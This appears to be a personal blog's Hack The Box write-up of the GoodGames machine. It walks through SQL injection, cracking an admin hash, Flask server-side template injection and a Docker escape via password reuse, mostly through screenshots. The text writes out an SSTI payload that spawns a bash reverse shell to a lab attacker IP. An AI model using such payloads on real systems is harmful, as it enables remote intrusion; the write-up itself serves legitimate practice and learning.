@@ -1,0 +1,144 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>HTB GoodGames | MOKIR</title>
+<meta name="description" content="SQLi past client-side checks, cracked admin hash, Flask SSTI in a container, then a Docker escape to root.">
+<meta name="color-scheme" content="dark">
+<link rel="icon" href="../img/mokir.png">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;600;800&family=IBM+Plex+Sans:wght@400;500&display=swap">
+<style>
+:root{--bg:#0b0f14;--panel:#101620;--line:#1f2b3a;--text:#d5dde8;--dim:#7d8da1;--amber:#ffb454;--red:#ff5f6d;--cyan:#5ccfe6;--violet:#c792ea;
+--mono:"JetBrains Mono",ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;--sans:"IBM Plex Sans",system-ui,-apple-system,"Segoe UI",sans-serif}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--text);font:400 1rem/1.7 var(--sans)}
+a{color:var(--cyan);text-underline-offset:3px}a:hover{color:var(--amber)}
+:focus-visible{outline:2px solid var(--amber);outline-offset:3px;border-radius:2px}
+.wrap{max-width:52rem;margin:0 auto;padding:0 1.25rem}
+header.nav{position:sticky;top:0;z-index:5;background:rgba(11,15,20,.92);backdrop-filter:blur(6px);border-bottom:1px solid var(--line)}
+.nav .wrap{display:flex;gap:1.5rem;align-items:center;height:3.25rem;font:600 .9rem var(--mono);max-width:60rem}
+.nav .brand{color:var(--amber);text-decoration:none;margin-right:auto}
+.nav a{color:var(--dim);text-decoration:none}.nav a:hover{color:var(--text)}
+.post-head{padding:3rem 0 1.5rem;border-bottom:1px solid var(--line);margin-bottom:2rem}
+.crumb{font:400 .82rem var(--mono);color:var(--dim);margin:0 0 1rem}
+.crumb a{color:var(--dim)}
+h1,h2,h3,h4,h5{font-family:var(--mono);line-height:1.25}
+h1{font-size:clamp(1.7rem,5vw,2.5rem);font-weight:800;letter-spacing:-.02em;margin:0 0 .8rem}
+h2{font-size:1.35rem;margin:2.4rem 0 .8rem;color:var(--amber)}
+h3{font-size:1.15rem;margin:2rem 0 .6rem;color:var(--amber)}
+h4,h5{font-size:1rem;margin:1.6rem 0 .5rem;color:var(--text)}
+.lede{color:var(--dim);margin:0 0 1rem;max-width:42rem}
+.meta{display:flex;flex-wrap:wrap;gap:.5rem;align-items:center;font:600 .78rem var(--mono);color:var(--dim)}
+.pill{border:1px solid currentColor;border-radius:3px;padding:.05rem .5rem}
+.easy{color:var(--cyan)}.medium{color:var(--amber)}.hard{color:var(--red)}.insane{color:var(--violet)}
+.tags span{font-weight:400;margin-right:.6rem}
+article p{margin:.35rem 0}
+article ul{margin:.4rem 0 .8rem;padding-left:1.3rem}
+article li{margin:.15rem 0}
+article li::marker{color:var(--amber)}
+article code{font:400 .88em var(--mono);background:var(--panel);border:1px solid var(--line);border-radius:3px;padding:.05rem .3rem}
+article pre{background:var(--panel);border:1px solid var(--line);border-left:3px solid var(--amber);border-radius:4px;padding:.8rem 1rem;overflow-x:auto;margin:.8rem 0}
+article pre code{background:none;border:0;padding:0;font-size:.85rem;line-height:1.55;white-space:pre}
+figure{margin:1rem 0}
+figure img{display:block;max-width:100%;height:auto;border:1px solid var(--line);border-radius:4px;background:#000}
+hr{border:0;border-top:1px dashed var(--line);margin:2rem 0}
+.table-wrap{overflow-x:auto;margin:1rem 0}
+table{border-collapse:collapse;font-size:.92rem;min-width:50%}
+th,td{border:1px solid var(--line);padding:.4rem .7rem;text-align:left;vertical-align:top}
+th{background:var(--panel);font-family:var(--mono);color:var(--amber);font-weight:600}
+.related{border:1px solid var(--line);border-radius:4px;padding:.8rem 1rem;margin:0 0 2rem;font-size:.95rem}
+.related b{font:600 .85rem var(--mono);color:var(--dim)}
+.pager{display:flex;justify-content:space-between;gap:1rem;border-top:1px solid var(--line);margin-top:3rem;padding:1.5rem 0 3rem;font:600 .85rem var(--mono)}
+.pager a{text-decoration:none;max-width:48%}
+.pager .next{text-align:right;margin-left:auto}
+footer{border-top:1px solid var(--line);padding:2rem 0 3rem;color:var(--dim);font-size:.88rem}
+@media (max-width:40rem){.nav .wrap{gap:1rem;font-size:.8rem}.post-head{padding-top:2rem}}
+</style>
+</head>
+<body>
+<header class="nav"><div class="wrap">
+  <a class="brand" href="../index.html">~/elyazidi</a>
+  <a href="../index.html#writeups">Writeups</a>
+  <a href="../index.html#skills">Skills</a>
+  <a href="../index.html#contact">Contact</a>
+</div></header>
+<main class="wrap">
+  <div class="post-head">
+    <p class="crumb"><a href="../index.html#writeups">writeups</a></p>
+    <h1>HTB GoodGames</h1>
+    <p class="lede">SQLi past client-side checks, cracked admin hash, Flask SSTI in a container, then a Docker escape to root.</p>
+    <div class="meta"><time datetime="2026-10-31">2026-10-31</time><span class="pill">HTB</span><span class="pill easy">easy</span><span class="tags"><span>#sqli</span><span>#sqlmap</span><span>#ssti</span><span>#docker-escape</span></span></div>
+  </div>
+  
+  <article>
+<figure><a href="img/htb-goodgames-01.webp" target="_blank"><img src="img/htb-goodgames-01.webp" width="1051" height="583" loading="lazy" alt="Screenshot 1 from htb-goodgames"></a></figure>
+<p>let&#x27;s scan the machine </p>
+<figure><a href="img/htb-goodgames-02.webp" target="_blank"><img src="img/htb-goodgames-02.webp" width="838" height="227" loading="lazy" alt="Screenshot 2 from htb-goodgames"></a></figure>
+<p>there is a web service</p>
+<figure><a href="img/htb-goodgames-03.webp" target="_blank"><img src="img/htb-goodgames-03.webp" width="1600" height="750" loading="lazy" alt="Screenshot 3 from htb-goodgames"></a></figure>
+<p>Accessing the web page and try to do some SQLi basic tricks</p>
+<p>but they say that I should enter valid email address, this is maybe client-side filtering.</p>
+<p>let&#x27;s capture the request with BurpSuite</p>
+<figure><a href="img/htb-goodgames-04.webp" target="_blank"><img src="img/htb-goodgames-04.webp" width="1586" height="817" loading="lazy" alt="Screenshot 4 from htb-goodgames"></a></figure>
+<p>intercepting the request and changing the email field to the payload</p>
+<figure><a href="img/htb-goodgames-05.webp" target="_blank"><img src="img/htb-goodgames-05.webp" width="1301" height="662" loading="lazy" alt="Screenshot 5 from htb-goodgames"></a></figure>
+<p>welcome Admin</p>
+<p>I am going to automate the process using sqlmap</p>
+<figure><a href="img/htb-goodgames-06.webp" target="_blank"><img src="img/htb-goodgames-06.webp" width="886" height="298" loading="lazy" alt="Screenshot 6 from htb-goodgames"></a></figure>
+<figure><a href="img/htb-goodgames-07.webp" target="_blank"><img src="img/htb-goodgames-07.webp" width="1600" height="616" loading="lazy" alt="Screenshot 7 from htb-goodgames"></a></figure>
+<p>we get a database main</p>
+<p>we&#x27;re going now to see tables inside main database</p>
+<figure><a href="img/htb-goodgames-08.webp" target="_blank"><img src="img/htb-goodgames-08.webp" width="1207" height="280" loading="lazy" alt="Screenshot 8 from htb-goodgames"></a></figure>
+<p>we have these tables now I think that the most interesting table here is user</p>
+<p>so let&#x27;s select the table and dump it</p>
+<figure><a href="img/htb-goodgames-09.webp" target="_blank"><img src="img/htb-goodgames-09.webp" width="1212" height="226" loading="lazy" alt="Screenshot 9 from htb-goodgames"></a></figure>
+<p>here we have the hash of the admin account.</p>
+<figure><a href="img/htb-goodgames-10.webp" target="_blank"><img src="img/htb-goodgames-10.webp" width="1513" height="582" loading="lazy" alt="Screenshot 10 from htb-goodgames"></a></figure>
+<p>using just crackstation I can reveal the password, which is superadministrator</p>
+<p>now let&#x27;s connect using the cracked password to the admin account</p>
+<figure><a href="img/htb-goodgames-11.webp" target="_blank"><img src="img/htb-goodgames-11.webp" width="1155" height="593" loading="lazy" alt="Screenshot 11 from htb-goodgames"></a></figure>
+<figure><a href="img/htb-goodgames-12.webp" target="_blank"><img src="img/htb-goodgames-12.webp" width="1237" height="763" loading="lazy" alt="Screenshot 12 from htb-goodgames"></a></figure>
+<p>here is the admin web profile</p>
+<p>there is icon at the right-top, clicking on it gets us to another subdomain, So I should add it on /etc/hosts to be resolved.</p>
+<figure><a href="img/htb-goodgames-13.webp" target="_blank"><img src="img/htb-goodgames-13.webp" width="1217" height="311" loading="lazy" alt="Screenshot 13 from htb-goodgames"></a></figure>
+<p>after adding subdomain to /etc/hosts file</p>
+<p>I get access to this login page</p>
+<figure><a href="img/htb-goodgames-14.webp" target="_blank"><img src="img/htb-goodgames-14.webp" width="1600" height="809" loading="lazy" alt="Screenshot 14 from htb-goodgames"></a></figure>
+<p>let&#x27;s first test the same credentials.</p>
+<p>not the full email just admin as username and superadministrator as password.</p>
+<figure><a href="img/htb-goodgames-15.webp" target="_blank"><img src="img/htb-goodgames-15.webp" width="1600" height="569" loading="lazy" alt="Screenshot 15 from htb-goodgames"></a></figure>
+<p>in settings changing admin data feauture give us the ability to test for Server-Side Template injection.</p>
+<p>we can abuse it to get RCE (Remote Code Execution)</p>
+<figure><a href="img/htb-goodgames-16.webp" target="_blank"><img src="img/htb-goodgames-16.webp" width="541" height="516" loading="lazy" alt="Screenshot 16 from htb-goodgames"></a></figure>
+<p>executing the command id using this payload</p>
+<p>{{ self.__init__.__globals__.__builtins__.__import__(&#x27;os&#x27;).popen(&#x27;id&#x27;).read() }}</p>
+<p>{{ self.__init__.__globals__.__builtins__.__import__(&#x27;os&#x27;).popen(&#x27;bash -c &quot;bash -i &gt;&amp; /dev/tcp/10.10.14.14/4444 0&gt;&amp;1&quot;&#x27;).read() }} </p>
+<p>this one to get a reverse shell</p>
+<figure><a href="img/htb-goodgames-17.webp" target="_blank"><img src="img/htb-goodgames-17.webp" width="1600" height="486" loading="lazy" alt="Screenshot 17 from htb-goodgames"></a></figure>
+<p>and here we are we get access as root</p>
+<figure><a href="img/htb-goodgames-18.webp" target="_blank"><img src="img/htb-goodgames-18.webp" width="793" height="220" loading="lazy" alt="Screenshot 18 from htb-goodgames"></a></figure>
+<p>now it&#x27;s time to get flags !!!!</p>
+<p>Great machine that shows me How I can abuse the SSTI vulnerability practically !!!</p>
+<p>I think that it&#x27;s over !!! hahahahah</p>
+<figure><a href="img/htb-goodgames-19.webp" target="_blank"><img src="img/htb-goodgames-19.webp" width="607" height="486" loading="lazy" alt="Screenshot 19 from htb-goodgames"></a></figure>
+<p>I get root just on a container </p>
+<figure><a href="img/htb-goodgames-20.webp" target="_blank"><img src="img/htb-goodgames-20.webp" width="790" height="307" loading="lazy" alt="Screenshot 20 from htb-goodgames"></a></figure>
+<p>Docker usually assigns the first address of the subnet to the host system in default configurations,</p>
+<p>so 172.19.0.2 might be the internal Docker IP address of the host .</p>
+<figure><a href="img/htb-goodgames-21.webp" target="_blank"><img src="img/htb-goodgames-21.webp" width="1348" height="90" loading="lazy" alt="Screenshot 21 from htb-goodgames"></a></figure>
+<p>there is ssh open on 172.19.0.1</p>
+<p>let&#x27;s test accessing augustus account using the same password (password reuse)</p>
+<figure><a href="img/htb-goodgames-22.webp" target="_blank"><img src="img/htb-goodgames-22.webp" width="1561" height="535" loading="lazy" alt="Screenshot 22 from htb-goodgames"></a></figure>
+<p>we&#x27;re in as augustus</p>
+<figure><a href="img/htb-goodgames-23.webp" target="_blank"><img src="img/htb-goodgames-23.webp" width="958" height="570" loading="lazy" alt="Screenshot 23 from htb-goodgames"></a></figure>
+<figure><a href="img/htb-goodgames-24.webp" target="_blank"><img src="img/htb-goodgames-24.webp" width="776" height="737" loading="lazy" alt="Screenshot 24 from htb-goodgames"></a></figure>
+<figure><a href="img/htb-goodgames-25.webp" target="_blank"><img src="img/htb-goodgames-25.webp" width="927" height="412" loading="lazy" alt="Screenshot 25 from htb-goodgames"></a></figure>
+  </article>
+  <nav class="pager" aria-label="More writeups"><a class="prev" href="htb-sau.html">← HTB Sau</a><a class="next" href="htb-devvortex.html">HTB Devvortex →</a></nav>
+</main>
+<footer><div class="wrap"><p>Abdellah El Yazidi, aka MOKIR. For education and legal testing only.</p></div></footer>
+</body>
+</html>
